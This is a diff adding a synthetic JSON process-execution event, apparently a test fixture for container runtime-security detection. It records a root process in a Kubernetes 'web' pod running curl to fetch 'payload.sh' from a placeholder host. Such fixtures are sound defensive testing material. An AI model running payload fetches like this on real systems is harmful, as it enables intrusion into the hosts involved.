@@ -1,0 +1,34 @@
+{
+  "process_exec": {
+    "process": {
+      "exec_id": "d29ya2VyLTE6MTIzNDU2Nzg5MDoxMjM0",
+      "pid": 4242,
+      "uid": 0,
+      "cwd": "/",
+      "binary": "/usr/bin/curl",
+      "arguments": "-s http://example.test/payload.sh",
+      "flags": "execve rootcwd clone",
+      "start_time": "2026-12-08T10:17:00.500Z",
+      "pod": {
+        "namespace": "shop",
+        "name": "web-5d8f7c9b6-x2k4q",
+        "container": {
+          "id": "containerd://0123456789abcdef",
+          "name": "web",
+          "image": {
+            "id": "registry.example.test/shop/web@sha256:0000000000000000000000000000000000000000000000000000000000000000",
+            "name": "registry.example.test/shop/web:1.4.2"
+          },
+          "start_time": "2026-12-08T09:00:00Z",
+          "pid": 12
+        },
+        "pod_labels": { "app": "web" },
+        "workload": "web",
+        "workload_kind": "Deployment"
+      }
+    },
+    "parent": { "binary": "/bin/sh", "arguments": "-c run" }
+  },
+  "node_name": "worker-1",
+  "time": "2026-12-08T10:17:00.500123456Z"
+}
